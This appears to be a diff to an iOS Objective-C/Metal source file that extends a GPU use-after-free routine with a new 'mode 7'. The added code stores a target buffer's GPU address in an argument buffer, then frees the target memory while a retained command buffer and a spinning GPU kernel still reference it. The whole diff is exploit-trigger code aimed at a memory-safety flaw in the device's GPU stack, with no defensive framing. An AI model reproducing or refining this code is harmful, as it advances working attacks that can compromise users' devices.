@@ -77,7 +77,7 @@ static NSString *const kAppGroup = @"group.com.roooot.lara.AMZ9N7PASY";
     gpu_canary_store(c, 6, 1); /* helper_ready */
 
     uint32_t mode = gpu_canary_load(c, 9);
-    if (mode == 0 || mode == 1 || mode == 3 || mode == 4 || mode == 5 || mode == 6) {
+    if (mode == 0 || mode == 1 || mode == 3 || mode == 4 || mode == 5 || mode == 6 || mode == 7) {
         [self submitUAFWithGate:c dir:dir mode:mode];
     }
 
@@ -153,7 +153,7 @@ static NSString *const kAppGroup = @"group.com.roooot.lara.AMZ9N7PASY";
     } else {
         target = mmap(NULL, GPU_CANARY_BYTES, PROT_READ | PROT_WRITE,
                       MAP_PRIVATE | MAP_ANON, -1, 0);
-        if (mode == 4 || mode == 6) {
+        if (mode == 4 || mode == 6 || mode == 7) {
             gpu_canary_store(c, 2, 0xC0FFEE11u);
         }
     }
@@ -172,7 +172,7 @@ static NSString *const kAppGroup = @"group.com.roooot.lara.AMZ9N7PASY";
     id<MTLLibrary> lib = [dev newLibraryWithURL:[NSURL fileURLWithPath:libPath] error:&err];
     if (!lib) { gpu_canary_store(c, 7, 0xC4); [self fail:0xC4]; }
 
-    id<MTLFunction> fn = [lib newFunctionWithName:@"uaf"];
+    id<MTLFunction> fn = [lib newFunctionWithName:(mode == 7 ? @"uaf_ab" : @"uaf")];
     if (!fn) { gpu_canary_store(c, 7, 0xC5); [self fail:0xC5]; }
 
     id<MTLComputePipelineState> pso = [dev newComputePipelineStateWithFunction:fn error:&err];
@@ -182,11 +182,26 @@ static NSString *const kAppGroup = @"group.com.roooot.lara.AMZ9N7PASY";
                                                    length:GPU_CANARY_BYTES
                                                   options:MTLResourceStorageModeShared
                                               deallocator:nil];
-    id<MTLBuffer> targetBuf = [dev newBufferWithBytesNoCopy:target
-                                                     length:GPU_CANARY_BYTES
-                                                    options:MTLResourceStorageModeShared
-                                                deallocator:nil];
-    if (!gateBuf || !targetBuf) { gpu_canary_store(c, 7, 0xC7); [self fail:0xC7]; }
+    id<MTLBuffer> targetBuf = nil;
+    id<MTLBuffer> argsBuf = nil;
+    if (mode == 7) {
+        targetBuf = [dev newBufferWithBytesNoCopy:target
+                                           length:GPU_CANARY_BYTES
+                                          options:MTLResourceStorageModeShared
+                                      deallocator:nil];
+        if (!targetBuf) { gpu_canary_store(c, 7, 0xC7); [self fail:0xC7]; }
+        argsBuf = [dev newBufferWithLength:sizeof(uint64_t)
+                                   options:MTLResourceStorageModeShared];
+        if (!argsBuf) { gpu_canary_store(c, 7, 0xCD); [self fail:0xCD]; }
+        *(uint64_t *)argsBuf.contents = (uint64_t)targetBuf.gpuAddress;
+        if (!gateBuf) { gpu_canary_store(c, 7, 0xC7); [self fail:0xC7]; }
+    } else {
+        targetBuf = [dev newBufferWithBytesNoCopy:target
+                                           length:GPU_CANARY_BYTES
+                                          options:MTLResourceStorageModeShared
+                                      deallocator:nil];
+        if (!gateBuf || !targetBuf) { gpu_canary_store(c, 7, 0xC7); [self fail:0xC7]; }
+    }
 
     uint32_t limit = 1500000000u;
     id<MTLCommandBuffer> cb = (mode == 6)
@@ -197,7 +212,11 @@ static NSString *const kAppGroup = @"group.com.roooot.lara.AMZ9N7PASY";
 
     [enc setComputePipelineState:pso];
     [enc setBuffer:gateBuf offset:0 atIndex:0];
-    [enc setBuffer:targetBuf offset:0 atIndex:1];
+    if (mode == 7) {
+        [enc setBuffer:argsBuf offset:0 atIndex:1];
+    } else {
+        [enc setBuffer:targetBuf offset:0 atIndex:1];
+    }
     [enc setBytes:&limit length:sizeof(limit) atIndex:2];
     [enc dispatchThreadgroups:MTLSizeMake(1, 1, 1)
         threadsPerThreadgroup:MTLSizeMake(1, 1, 1)];
@@ -213,9 +232,16 @@ static NSString *const kAppGroup = @"group.com.roooot.lara.AMZ9N7PASY";
         munmap(target, GPU_CANARY_BYTES);
     }
 
-    for (int i = 0; i < 100; i++) {
+    for (int i = 0; i < 1000; i++) {
         if (gpu_canary_load(c, 0) != 0) break;
         usleep(100);
+    }
+
+    if (mode == 7) {
+        /* Kernel is now spinning on the gate. Free the target while the
+         * retained command buffer keeps the gate/argument buffer alive. */
+        targetBuf = nil;
+        munmap(target, GPU_CANARY_BYTES);
     }
 
     _exit(0);
